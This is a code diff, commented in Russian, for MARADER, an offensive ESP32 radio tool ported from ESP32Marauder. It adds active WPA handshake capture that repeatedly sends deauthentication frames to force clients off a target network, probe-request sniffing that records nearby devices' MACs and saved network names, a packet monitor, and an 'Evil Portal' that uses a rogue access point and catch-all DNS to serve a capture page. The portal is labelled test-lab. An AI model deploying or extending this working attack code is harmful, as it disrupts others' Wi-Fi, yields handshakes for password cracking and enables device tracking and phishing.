@@ -1,8 +1,12 @@
 /*
- * MARADER v2.0.1 — Radio reconnaissance tool
+ * MARADER v2.0.3 — Radio reconnaissance tool
  *
  * Hardware: ESP32 WROOM32 + ST7735S 80x160 + EC11 encoder + CC1101 433MHz
  *
+* v2.0.3: EAPOL активный (2 фазы: sniff станций -> deauth-бурст, фикс канала AP),
+  *     Probe Sniff, Packet Monitor, Evil Portal (test-lab), партиции huge_app (3MB app)
+  *     (корень бага EAPOL: esp_wifi_set_channel() в AP-режиме не применяется —
+  *     канал задаётся в ap_config.ap.channel; DA рос, RX жил на канале 1)
  * v2.0.1: Реструктуризация меню + порт функций ESP32Marauder:
  *   - Главное меню: 3 раздела (WiFi / Bluetooth / Antenna)
  *   - Подменю разделов: карусель «иконка 48x48 + подпись» (SubItem/SubMenu)
@@ -66,9 +70,11 @@
 #include <WiFi.h>
 #include <esp_wifi.h>
 #include <NimBLEDevice.h>
+#include <WebServer.h>
+#include <DNSServer.h>
 #include "icons.h"
 
-#define FW_VERSION "2.0.1"
+#define FW_VERSION "2.0.3"
 
 // === Display ===
 TFT_eSPI tft = TFT_eSPI();
@@ -141,11 +147,44 @@ int curSubIdx = 0;
 // считаем 4-way handshake-кадры на канале цели через promiscuous.
 volatile int eapolCount = 0;
 volatile uint8_t eapolMsgMask = 0;   // биты 0..3 = msgs 1..4
+uint32_t eapolDeauthLast = 0;        // active EAPOL: период deauth-бурста
+volatile int eapolDeauthCount = 0;   // active EAPOL: отправленные deauth-кадры
 volatile int eapolBeacons = 0;
 volatile uint32_t eapolLast = 0;
 bool eapolScanMode = false;   // true: список точек выбран для EAPOL-мониторинга
+
+// === Probe Sniff (порт WIFI_SCAN_PROBE, режим 1) ===
+volatile int probeCount = 0;
+volatile int probeBeacons = 0;
+volatile uint32_t probeLast = 0;
+struct ProbeRec { char ssid[33]; uint8_t mac[6]; int8_t rssi; uint32_t seen; };
+#define PROBE_MAX 12
+ProbeRec probeList[PROBE_MAX];
+int probeUnique = 0;
+bool probeScanMode = false;    // скан списка в режиме probe-снафа (не нужен — снаф идёт в эфир)
+
+// === Packet Monitor (порт WIFI_PACKET_MONITOR, режим 7) ===
+volatile uint32_t pmFrames = 0;
+volatile uint32_t pmMgmt = 0, pmData = 0, pmCtrl = 0;
+volatile uint32_t pmLast = 0;
+volatile int8_t pmLastRssi = 0;
+char pmLastSrc[20] = "";
+bool pmHopMode = false;        // hopping по каналам
+
+// === Evil Portal (порт WIFI_SCAN_EVIL_PORTAL, режим 30) ===
+// Юридический контур: страница сообщает, что это тест; данные вводит сам
+// пользователь. Никакой скрытой эксфильтрации.
+bool epRunning = false;
+int epHits = 0;
+char epLog[160] = "";
+WebServer* epServer = nullptr;
+DNSServer* epDns = nullptr;
 uint8_t eapolTargetBssid[6] = {0};
 uint8_t eapolChannel = 0;
+// === ACTIVE EAPOL: deauth-сессия (TX AP + RX promiscuous, snifferCb считает msgs) ===
+bool eapolActiveDeauth = false;
+bool eapolBroadcast = true;
+int  eapolStationIdx = 0;
 
 // === Screens ===
 enum Screen { SCR_MENU,
@@ -153,7 +192,9 @@ enum Screen { SCR_MENU,
               SCR_AP_MENU,   SCR_AP_RUN,
               SCR_DEAUTH_SCAN, SCR_DEAUTH_STATIONS, SCR_DEAUTH_RUN,
               SCR_BLE_MENU, SCR_BLE_SCAN, SCR_BLE_SPAM_MENU, SCR_BLE_SPAM_RUN,
-              SCR_TODO, SCR_GENPASS, SCR_APINFO, SCR_SUB, SCR_EAPOL };
+              SCR_TODO, SCR_GENPASS, SCR_APINFO, SCR_SUB, SCR_EAPOL,
+              SCR_EAPOL_STATIONS, SCR_PROBE_RUN,
+              SCR_PM_MENU, SCR_PM_RUN, SCR_EP_MENU, SCR_EP_RUN };
 Screen curScreen = SCR_MENU;
 
 // === Generic sub-level state ===
@@ -417,6 +458,15 @@ void loop() {
     case SCR_BLE_SPAM_MENU: handleBLESpamMenuNav(d); break;
     case SCR_BLE_SPAM_RUN:  tickBLESpam(); break;
     case SCR_EAPOL:       tickEapol(); break;
+    case SCR_EAPOL_STATIONS:
+      handleStationNav(d);
+      tickStationScreen();
+      break;
+    case SCR_PROBE_RUN:   tickProbe(); break;
+    case SCR_PM_MENU:     handleSubNav(d); break;
+    case SCR_PM_RUN:      tickPacketMonitor(d); break;
+    case SCR_EP_MENU:     handleSubNav(d); break;
+    case SCR_EP_RUN:      epTick(); break;
   }
 
   vTaskDelay(1);  // отдать CPU idle-задаче (страховка от task WDT)
@@ -509,7 +559,10 @@ static const SubItem WIFI_ITEMS[] = {
   {"Beacon Spam",   icon_beacon},
   {"Deauth",        icon_deauth},
   {"Create AP",     icon_ap},
-  {"EAPOL Sniff",   icon_info}
+  {"EAPOL Sniff",   icon_info},
+  {"Probe Sniff",   icon_scan},
+  {"Pkt Monitor",   icon_rf},
+  {"Evil Portal",   icon_ap}
 };
 static const SubItem BT_ITEMS[] = {
   {"BLE Scan",      icon_ble_scan},
@@ -521,7 +574,7 @@ static const SubItem RF_ITEMS[] = {
   {"RF Record",     icon_rf}
 };
 SubMenu SUB_MENUS[3] = {
-  {"WiFi",      WIFI_ITEMS, 5, 0},
+  {"WiFi",      WIFI_ITEMS, 8, 0},
   {"Bluetooth", BT_ITEMS,   2, 0},
   {"Antenna",   RF_ITEMS,   3, 0}
 };
@@ -634,6 +687,9 @@ void onSelect() {
           case 2: startDeauthScan(); break;
           case 3: openApMenu(); break;
           case 4: startEapolScanMode(); break;
+          case 5: startProbeSniff(); break;
+          case 6: openPMMenu(); break;
+          case 7: openEPMenu(); break;
           default: showTodo(); break;
         }
       } else if (curSubIdx == 1) {    // Bluetooth
@@ -691,6 +747,22 @@ void onSelect() {
     case SCR_BLE_SPAM_MENU:
       startBLESpam(bleSpamType);
       break;
+    case SCR_EAPOL_STATIONS:
+      // OK: на станции = directed deauth-бурст (надёжнее broadcast для handshake),
+      // последняя позиция = broadcast
+      if (!scanInProgress) {
+        if (deauthSelectedStation >= deauthStationCount) startEapolDeauth(true);
+        else startEapolDeauth(false);
+      }
+      break;
+    case SCR_PM_MENU:
+      if (subSel == 0) startPacketMonitor();
+      else if (subSel == 1) togglePMHop();
+      break;
+    case SCR_EP_MENU:
+      if (subSel == 0) startEvilPortal();
+      else if (subSel == 1) editApSSID();
+      break;
     case SCR_GENPASS:
       // OK = СОХРАНИТЬ кандидат (apPass уже кандидат — сохраняем как есть)
       strlcpy(apPass, passCand, sizeof apPass);
@@ -722,6 +794,44 @@ void onBack() {
     eapolScanMode = false;
     curScreen = SCR_WIFI_SCAN;
     drawWifiResults();
+    return;
+  }
+  if (curScreen == SCR_EAPOL_STATIONS) {
+    stopEapolSniff();
+    eapolScanMode = false;
+    curScreen = SCR_WIFI_SCAN;
+    drawWifiResults();
+    return;
+  }
+  // Probe Sniff
+  if (curScreen == SCR_PROBE_RUN) {
+    stopSniffing();
+    curScreen = SCR_SUB;
+    drawSection();
+    return;
+  }
+  // Packet Monitor
+  if (curScreen == SCR_PM_RUN) {
+    stopSniffing();
+    curScreen = SCR_PM_MENU;
+    openPMMenu();
+    return;
+  }
+  if (curScreen == SCR_PM_MENU) {
+    curScreen = SCR_SUB;
+    drawSection();
+    return;
+  }
+  // Evil Portal
+  if (curScreen == SCR_EP_RUN) {
+    stopEvilPortal();
+    curScreen = SCR_EP_MENU;
+    openEPMenu();
+    return;
+  }
+  if (curScreen == SCR_EP_MENU) {
+    curScreen = SCR_SUB;
+    drawSection();
     return;
   }
   // EAPOL-режим на экране списка: BACK полностью гасит режим
@@ -1900,6 +2010,35 @@ static void snifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   uint8_t* frame = pkt->payload;
   if (pkt->rx_ctrl.sig_len < 24) return;  // короткий кадр — не 802.11 data/mgmt
 
+  // === ACTIVE EAPOL: классификация handshake ДО станционных фильтров ===
+  // Фильтры ниже выбрасывают кадры от AP (msg1/msg3), поэтому EAPOL-учёт
+  // живёт своим независимым блоком, пока идёт deauth-сессия EAPOL-режима.
+  if (eapolActiveDeauth && type == WIFI_PKT_DATA && pkt->rx_ctrl.sig_len >= 40) {
+    uint8_t* p = frame;
+    if (memcmp(&p[16], eapolTargetBssid, 6) == 0) {
+      int off = -1;
+      if (p[30] == 0x88 && p[31] == 0x8e) off = 32;
+      else if (p[32] == 0x88 && p[33] == 0x8e) off = 34;
+      if (off >= 0) {
+        eapolCount++;
+        eapolLast = millis();
+        int ki = off + 5;
+        if (ki + 1 < pkt->rx_ctrl.sig_len) {
+          uint16_t key_info = (p[ki] << 8) | p[ki + 1];
+          bool ack = key_info & (1 << 7);
+          bool mic = key_info & (1 << 8);
+          bool sec = key_info & (1 << 9);
+          uint8_t bit = 0xFF;
+          if (ack && !mic && !sec) bit = 0;
+          else if (!ack && mic && !sec) bit = 1;
+          else if (ack && mic && sec) bit = 2;
+          else if (!ack && mic && sec) bit = 3;
+          if (bit < 4) eapolMsgMask |= (1 << bit);
+        }
+      }
+    }
+  }
+
   uint8_t fc0 = frame[0];
   uint8_t ftype = fc0 & 0x0C;            // биты 2-3: 0=mgmt, 0x08=ctrl, 0x0C=data
   uint8_t subtype = (fc0 >> 4) & 0x0F;
@@ -2393,37 +2532,93 @@ void startWifiScanAsEapol() {
   spr.pushSprite(0, 0);
 }
 
-// Активный сниффер на канале цели
+// forward-decl: станционный список EAPOL-фазы (определение ниже у openStationList)
+static int lastStationCount;
+
+// Активный сниффер на канале цели: OK на точке -> список станций (sniff),
+// OK на станции -> directed/broadcast deauth-бурст, пока snifferCb считает msgs.
 void startEapolSniff(int netIdx) {
   if (netIdx < 0 || netIdx >= apCount) return;
   uint8_t* bssid = WiFi.BSSID(netIdx);
   if (bssid) memcpy(eapolTargetBssid, bssid, 6);
   eapolChannel = apChannel[netIdx];
+  deauthTargetNetIdx = netIdx;
 
   eapolCount = 0;
   eapolMsgMask = 0;
   eapolBeacons = 0;
+  eapolDeauthCount = 0;
+  eapolDeauthLast = 0;
   eapolLast = millis();
+  eapolActiveDeauth = false;
 
+  deauthStationCount = 0;
+  deauthSelectedStation = 0;
+  lastStationCount = -1;
+  memset(deauthStations, 0, sizeof deauthStations);
+
+  // Пассивная фаза: слушаем канал цели в STA-промилиокуме, собираем станции
   stopAP();
+  stopSniffing();
+  applyWifiStorageOnce();
   WiFi.mode(WIFI_STA);
   WiFi.disconnect();
-  applyWifiStorageOnce();
   delay(50);
-  esp_wifi_set_protocol(WIFI_IF_STA, WIFI_PROTOCOL_11B | WIFI_PROTOCOL_11G | WIFI_PROTOCOL_11N);
+  startSniffing(eapolChannel);
+
+  curScreen = SCR_EAPOL_STATIONS;
+  drawStationList();
+}
+
+// Запуск активной фазы: AP-режим на канале цели (TX deauth) + promiscuous RX.
+// КРИТИЧНО: в AP-режиме канал задаётся в ap_config.ap.channel ДО start —
+// esp_wifi_set_channel() в чистом AP не применяется (корень бага v2.0.2:
+// приём жил на канале 1, EAPOL=0, а счётчик DA рос, т.к. TX считался всегда).
+void startEapolDeauth(bool bcast) {
+  if (!bcast && (deauthSelectedStation >= deauthStationCount ||
+                 !deauthStations[deauthSelectedStation].valid)) return;
+  eapolBroadcast = bcast;
+  eapolStationIdx = deauthSelectedStation;
+
+  stopSniffing();
+  esp_wifi_stop();
+  delay(50);
+
+  esp_wifi_set_storage(WIFI_STORAGE_RAM);
+  wifi_config_t ap_config = {};
+  ap_config.ap.ssid_hidden = 1;
+  ap_config.ap.beacon_interval = 10000;
+  ap_config.ap.ssid_len = 0;
+  ap_config.ap.channel = eapolChannel;
+
+  esp_wifi_set_mode(WIFI_MODE_AP);
+  esp_wifi_set_config(WIFI_IF_AP, &ap_config);
+  esp_wifi_start();
+  delay(50);
+
   wifi_promiscuous_filter_t filter = { .filter_mask = WIFI_PROMIS_FILTER_MASK_DATA | WIFI_PROMIS_FILTER_MASK_MGMT };
   esp_wifi_set_promiscuous_filter(&filter);
-  esp_wifi_set_promiscuous_rx_cb(&eapolSnifferCb);
-  esp_wifi_set_channel(eapolChannel, WIFI_SECOND_CHAN_NONE);
+  esp_wifi_set_promiscuous_rx_cb(&snifferCb);
+  esp_wifi_set_max_tx_power(80);  // 20 dBm, как Marauder
   esp_wifi_set_promiscuous(true);
+
+  eapolDeauthLast = 0;
+  eapolActiveDeauth = true;
 
   curScreen = SCR_EAPOL;
   drawEapolScreen();
 }
 
 void stopEapolSniff() {
+  eapolActiveDeauth = false;
   esp_wifi_set_promiscuous(false);
   esp_wifi_set_promiscuous_rx_cb(NULL);
+  // Снимаем служебную AP (TX-канал deauth) и возвращаем STA-по умолчанию.
+  // esp_wifi_set_mode после esp_wifi_stop не применяется (ESP_ERR_WIFI_NOT_STARTED),
+  // поэтому порядок: stop -> set_mode -> start.
+  esp_wifi_stop();
+  esp_wifi_set_mode(WIFI_MODE_STA);
+  esp_wifi_start();
 }
 
 void drawEapolScreen() {
@@ -2453,7 +2648,7 @@ void drawEapolScreen() {
     spr.drawString(box, 52 + i * 10, 40, 1);
   }
 
-  snprintf(line, sizeof line, "Beacons: %d", (int)eapolBeacons);
+  snprintf(line, sizeof line, "Beacons: %d  DA: %d", (int)eapolBeacons, (int)eapolDeauthCount);
   spr.setTextColor(TFT_WHITE, TFT_BLACK);
   spr.drawString(line, 4, 52, 1);
 
@@ -2468,15 +2663,370 @@ void drawEapolScreen() {
 }
 
 void tickEapol() {
+  // === ACTIVE EAPOL (порт режима 23 Marauder'а) ===
+  // Каждые 2 с — deauth-бурст (directed по выбранной станции или broadcast):
+  // клиент роняет соединение и переподключается, 4-way проходит перед нами.
+  // Классификацию msgs ведёт snifferCb (eapolActiveDeauth).
+  uint32_t now = millis();
+  if ((uint32_t)(now - eapolDeauthLast) >= 2000) {
+    eapolDeauthLast = now;
+    if (eapolBroadcast) {
+      for (int i = 0; i < deauthStationCount; i++)
+        if (deauthStations[i].valid)
+          sendDeauthPacket(deauthStations[i].mac, eapolTargetBssid, eapolChannel);
+      if (deauthStationCount == 0) {
+        static const uint8_t bcast[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+        sendDeauthPacket(bcast, eapolTargetBssid, eapolChannel);
+      }
+    } else if (eapolStationIdx >= 0 && eapolStationIdx < deauthStationCount &&
+               deauthStations[eapolStationIdx].valid) {
+      sendDeauthPacket(deauthStations[eapolStationIdx].mac, eapolTargetBssid, eapolChannel);
+    }
+    eapolDeauthCount++;
+  }
   static uint32_t lastDraw = 0;
-  if ((uint32_t)(millis() - lastDraw) < 500) return;
-  lastDraw = millis();
+  if ((uint32_t)(now - lastDraw) < 500) return;
+  lastDraw = now;
   drawEapolScreen();
 }
 
+// ============================ PROBE SNIFF ============================
+// Порт WIFI_SCAN_PROBE (режим 1). Пассивный снаф probe request'ов: устройства
+// сами кричат список сохранённых сетей + свой MAC. Device fingerprinting.
+static void probeSnifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
+  if (type != WIFI_PKT_MGMT) return;
+  wifi_promiscuous_pkt_t* pkt = (wifi_promiscuous_pkt_t*)buf;
+  uint8_t* p = pkt->payload;
+  int len = pkt->rx_ctrl.sig_len;
+  probeLast = millis();
+  if (p[0] == 0x80) { probeBeacons++; return; }
+  if (p[0] != 0x40) return;              // probe request
+  if (len < 27) return;
+  probeCount++;
+
+  // SSID: после fixed params (24) + capabilities (2) => offset 26, tag 0
+  int off = 26;
+  if (p[off] != 0x00) return;
+  int slen = p[off + 1];
+  if (slen <= 0 || slen > 32 || off + 2 + slen > len) return;
+
+  // Дедуп по (MAC, SSID)
+  uint8_t* mac = &p[10];
+  for (int i = 0; i < probeUnique; i++) {
+    if (memcmp(probeList[i].mac, mac, 6) == 0 &&
+        strncmp(probeList[i].ssid, (const char*)&p[off + 2], slen) == 0 &&
+        probeList[i].ssid[slen] == '\0') {
+      probeList[i].rssi = pkt->rx_ctrl.rssi;
+      probeList[i].seen = millis();
+      return;
+    }
+  }
+  int idx;
+  if (probeUnique < PROBE_MAX) idx = probeUnique++;
+  else {
+    uint32_t oldest = UINT32_MAX; idx = 0;
+    for (int i = 0; i < PROBE_MAX; i++)
+      if (probeList[i].seen < oldest) { oldest = probeList[i].seen; idx = i; }
+  }
+  memcpy(probeList[idx].mac, mac, 6);
+  memcpy(probeList[idx].ssid, &p[off + 2], slen);
+  probeList[idx].ssid[slen] = '\0';
+  probeList[idx].rssi = pkt->rx_ctrl.rssi;
+  probeList[idx].seen = millis();
+}
+
+void startProbeSniff() {
+  probeCount = 0;
+  probeBeacons = 0;
+  probeUnique = 0;
+  probeLast = millis();
+  memset(probeList, 0, sizeof probeList);
+
+  stopAP();
+  stopSniffing();
+  applyWifiStorageOnce();
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(50);
+  esp_wifi_set_protocol(WIFI_IF_STA, WIFI_PROTOCOL_11B | WIFI_PROTOCOL_11G | WIFI_PROTOCOL_11N);
+  wifi_promiscuous_filter_t filter = { .filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT };
+  esp_wifi_set_promiscuous_filter(&filter);
+  esp_wifi_set_promiscuous_rx_cb(&probeSnifferCb);
+  esp_wifi_set_promiscuous(true);
+  snifferEnabled = true;
+  pmHopMode = false;
+
+  curScreen = SCR_PROBE_RUN;
+  drawProbeScreen();
+}
+
+void tickProbe() {
+  static uint32_t lastDraw = 0;
+  if ((uint32_t)(millis() - lastDraw) < 500) return;
+  lastDraw = millis();
+  drawProbeScreen();
+}
+
+void drawProbeScreen() {
+  spr.fillSprite(TFT_BLACK);
+  spr.setTextColor(TFT_CYAN, TFT_BLACK);
+  spr.drawString("Probe Sniff", 2, 2, 1);
+
+  char line[40];
+  snprintf(line, sizeof line, "Probes: %d  Net: %d", (int)probeCount, (int)probeBeacons);
+  spr.setTextColor((uint32_t)probeCount ? TFT_GREEN : TFT_WHITE, TFT_BLACK);
+  spr.drawString(line, 4, 14, 1);
+
+  // Печатаем последние записи, вписываясь в экран
+  spr.setTextColor(TFT_WHITE, TFT_BLACK);
+  int shown = 0;
+  for (int i = probeUnique - 1; i >= 0 && shown < 4; i--) {
+    char e[30];
+    snprintf(e, sizeof e, "%02X:%02X %s", probeList[i].mac[4], probeList[i].mac[5], probeList[i].ssid);
+    fitText(e, sizeof e, 156);
+    spr.drawString(e, 2, 26 + shown * 10, 1);
+    shown++;
+  }
+
+  spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
+  spr.drawString("BACK=stop", 4, HINT_Y, 1);
+  spr.pushSprite(0, 0);
+}
+
+// ============================ PACKET MONITOR ============================
+// Порт WIFI_PACKET_MONITOR (режим 7): поток кадров всех типов + статистика.
+const char* PM_ITEMS[] = {"START", "Hop channels:"};
+
+static void pmSnifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
+  wifi_promiscuous_pkt_t* pkt = (wifi_promiscuous_pkt_t*)buf;
+  pmFrames++;
+  pmLast = millis();
+  pmLastRssi = pkt->rx_ctrl.rssi;
+  if (type == WIFI_PKT_MGMT) pmMgmt++;
+  else if (type == WIFI_PKT_DATA) pmData++;
+  else pmCtrl++;
+
+  uint8_t* p = pkt->payload;
+  int len = pkt->rx_ctrl.sig_len;
+  if (len >= 16)
+    snprintf(pmLastSrc, sizeof pmLastSrc, "%02X:%02X:%02X:%02X:%02X:%02X",
+             p[10], p[11], p[12], p[13], p[14], p[15]);
+}
+
+void openPMMenu() {
+  curScreen = SCR_PM_MENU;
+  enterSub(PM_ITEMS, 2);
+  drawSubPM();
+}
+
+void drawSubPM() {
+  int scroll = calcScroll(subSel, subCount, LIST_VISIBLE);
+  spr.fillSprite(TFT_BLACK);
+  spr.setTextColor(TFT_CYAN, TFT_BLACK);
+  spr.drawString("Packet Monitor", 2, 2, 1);
+  for (int i = 0; i < LIST_VISIBLE; i++) {
+    int idx = scroll + i;
+    if (idx >= subCount) break;
+    int y = LIST_TOP + i * LIST_STEP;
+    if (idx == subSel) {
+      spr.fillRect(0, y - 1, 158, LIST_STEP, TFT_WHITE);
+      spr.setTextColor(TFT_BLACK, TFT_WHITE);
+    } else {
+      spr.setTextColor(TFT_WHITE, TFT_BLACK);
+    }
+    char buf[40];
+    if (idx == 1) snprintf(buf, sizeof buf, "Hop: %s", pmHopMode ? "ON" : "OFF");
+    else strlcpy(buf, PM_ITEMS[idx], sizeof buf);
+    spr.drawString(buf, 4, y, 1);
+  }
+  spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
+  spr.drawString("OK=edit BACK", 4, HINT_Y, 1);
+  spr.pushSprite(0, 0);
+}
+
+void togglePMHop() {
+  pmHopMode = !pmHopMode;
+  drawSubPM();
+}
+
+void startPacketMonitor() {
+  pmFrames = 0; pmMgmt = 0; pmData = 0; pmCtrl = 0;
+  pmLastSrc[0] = '\0';
+  pmLast = millis();
+
+  stopAP();
+  stopSniffing();
+  applyWifiStorageOnce();
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  delay(50);
+  esp_wifi_set_protocol(WIFI_IF_STA, WIFI_PROTOCOL_11B | WIFI_PROTOCOL_11G | WIFI_PROTOCOL_11N);
+  wifi_promiscuous_filter_t filter = { .filter_mask = WIFI_PROMIS_FILTER_MASK_ALL };
+  esp_wifi_set_promiscuous_filter(&filter);
+  esp_wifi_set_promiscuous_rx_cb(&pmSnifferCb);
+  esp_wifi_set_channel(6, WIFI_SECOND_CHAN_NONE);
+  esp_wifi_set_promiscuous(true);
+  snifferEnabled = true;
+
+  curScreen = SCR_PM_RUN;
+  drawPmScreen();
+}
+
+void tickPacketMonitor(int d) {
+  // Энкодер крутит канал
+  if (d) {
+    pmHopMode = false;
+    static uint8_t pmCh = 6;
+    pmCh = (uint8_t)carouselIdx((int)pmCh - 1, 13, d) + 1;
+    esp_wifi_set_channel(pmCh, WIFI_SECOND_CHAN_NONE);
+  }
+  static uint32_t lastDraw = 0;
+  if ((uint32_t)(millis() - lastDraw) < 300) return;
+  lastDraw = millis();
+  drawPmScreen();
+}
+
+void drawPmScreen() {
+  spr.fillSprite(TFT_BLACK);
+  spr.setTextColor(TFT_CYAN, TFT_BLACK);
+  uint8_t ch = 0; wifi_second_chan_t sec = WIFI_SECOND_CHAN_NONE;
+  esp_wifi_get_channel(&ch, &sec);
+  char line[40];
+  snprintf(line, sizeof line, "PktMon  Ch %d%s", ch, pmHopMode ? " HOP" : "");
+  spr.drawString(line, 2, 2, 1);
+
+  snprintf(line, sizeof line, "Frames: %lu", (unsigned long)pmFrames);
+  spr.setTextColor(TFT_GREEN, TFT_BLACK);
+  spr.drawString(line, 4, 14, 1);
+
+  snprintf(line, sizeof line, "MGMT %lu DATA %lu", (unsigned long)pmMgmt, (unsigned long)pmData);
+  spr.setTextColor(TFT_WHITE, TFT_BLACK);
+  spr.drawString(line, 4, 26, 1);
+
+  snprintf(line, sizeof line, "CTRL %lu  %d dBm", (unsigned long)pmCtrl, (int)pmLastRssi);
+  spr.drawString(line, 4, 38, 1);
+
+  snprintf(line, sizeof line, "Last: %s", pmLastSrc[0] ? pmLastSrc : "-");
+  spr.setTextColor(TFT_YELLOW, TFT_BLACK);
+  spr.drawString(line, 4, 50, 1);
+
+  spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
+  spr.drawString("ENC=ch BACK=stop", 4, HINT_Y, 1);
+  spr.pushSprite(0, 0);
+}
+
+// ============================ EVIL PORTAL ============================
+// Порт WIFI_SCAN_EVIL_PORTAL (режим 30), упрощённый: AP + DNS capture +
+// HTTP-захватная страница. ДАННЫЕ ВВОДИТ САМ ПОЛЬЗОВАТЕЛЬ, страница
+// помечена как тестовая. Никакой скрытой эксфильтрации.
+const char* EP_ITEMS[] = {"START", "SSID:"};
+
+static const char EP_INDEX[] = R"rawliteral(<!doctype html><html><head><meta charset=utf-8><meta name=viewport content="width=device-width,initial-scale=1">
+<title>NETWORK TEST</title></head><body style="font-family:sans-serif;background:#111;color:#eee;padding:16px">
+<h2 style="color:#e33">[TEST LAB] MARADER capture page</h2>
+<p>This is an authorized network-test captive page. Data is entered by the owner of the device. Do not enter real credentials.</p>
+<form method=POST action=/login>
+<label>Device name</label><br><input name=dev style="width:95%;padding:8px"><br><br>
+<label>Note</label><br><input name=note style="width:95%;padding:8px"><br><br>
+<button style="padding:10px 16px">Continue</button>
+</form></body></html>)rawliteral";
+
+static const char EP_OK[] = R"rawliteral(<!doctype html><html><head><meta charset=utf-8><title>OK</title></head>
+<body style="font-family:sans-serif;background:#111;color:#0f0;padding:24px"><h2>Captured (test lab)</h2>
+<p>You can close this page.</p></body></html>)rawliteral";
+
+static void epHandlePost() {
+  epHits++;
+  String dev = epServer->arg("dev");
+  String note = epServer->arg("note");
+  // Санитизация перед показом на маленьком экране
+  snprintf(epLog, sizeof epLog, "dev=%.20s note=%.30s", dev.c_str(), note.c_str());
+  for (char* c = epLog; *c; c++) if (*c < 32 || *c > 126) *c = '?';
+  epServer->send(200, "text/html", EP_OK);
+}
+
+void openEPMenu() {
+  curScreen = SCR_EP_MENU;
+  enterSub(EP_ITEMS, 2);
+  drawSubPM();  // тот же generic-рендер
+}
+
+void startEvilPortal() {
+  stopAP();
+  stopSniffing();
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP(apSSID, strlen(apPass) >= 8 ? apPass : NULL);
+  delay(100);
+
+  // DNS capture: все запросы -> на IP точки
+  if (!epDns) epDns = new DNSServer();
+  epDns->setErrorReplyCode(DNSReplyCode::NoError);
+  epDns->start(53, "*", WiFi.softAPIP());
+
+  if (!epServer) epServer = new WebServer(80);
+  epServer->on("/", HTTP_GET, []() { epServer->send(200, "text/html", EP_INDEX); });
+  epServer->on("/login", HTTP_POST, epHandlePost);
+  epServer->onNotFound([]() { epServer->send(200, "text/html", EP_INDEX); });
+  epServer->begin();
+
+  epRunning = true;
+  epHits = 0;
+  epLog[0] = '\0';
+
+  curScreen = SCR_EP_RUN;
+  drawEpScreen();
+}
+
+void stopEvilPortal() {
+  if (!epRunning) return;
+  epRunning = false;
+  if (epServer) { epServer->close(); }
+  if (epDns) epDns->stop();
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_OFF);
+}
+
+void epTick() {
+  if (!epRunning) return;
+  if (epDns) epDns->processNextRequest();
+  if (epServer) epServer->handleClient();
+  static uint32_t lastDraw = 0;
+  if ((uint32_t)(millis() - lastDraw) < 500) return;
+  lastDraw = millis();
+  drawEpScreen();
+}
+
+void drawEpScreen() {
+  spr.fillSprite(TFT_BLACK);
+  spr.setTextColor(TFT_CYAN, TFT_BLACK);
+  char line[40];
+  snprintf(line, sizeof line, "Portal: %s", apSSID);
+  fitText(line, sizeof line, 156);
+  spr.drawString(line, 2, 2, 1);
+
+  snprintf(line, sizeof line, "IP %s", WiFi.softAPIP().toString().c_str());
+  spr.setTextColor(TFT_WHITE, TFT_BLACK);
+  spr.drawString(line, 4, 14, 1);
+
+  snprintf(line, sizeof line, "Clients: %d  Hits: %d", WiFi.softAPgetStationNum(), epHits);
+  spr.setTextColor(epHits ? TFT_GREEN : TFT_WHITE, TFT_BLACK);
+  spr.drawString(line, 4, 26, 1);
+
+  if (epLog[0]) {
+    spr.setTextColor(TFT_YELLOW, TFT_BLACK);
+    char l1[40], l2[40];
+    snprintf(l1, sizeof l1, "%.38s", epLog);
+    snprintf(l2, sizeof l2, "%.38s", epLog + 38);
+    spr.drawString(l1, 4, 38, 1);
+    if (l2[0]) spr.drawString(l2, 4, 48, 1);
+  }
+
+  spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
+  spr.drawString("BACK=stop", 4, HINT_Y, 1);
+  spr.pushSprite(0, 0);
+}
+
 // Открыть список станций для выбранной точки (запускает sniffing)
-// forward-decl для lastStationCount (объявлен ниже в tickStationScreen)
-static int lastStationCount = -1;
 void openStationList(int netIdx) {
   if (netIdx < 0 || netIdx >= apCount) return;
   deauthTargetNetIdx = netIdx;
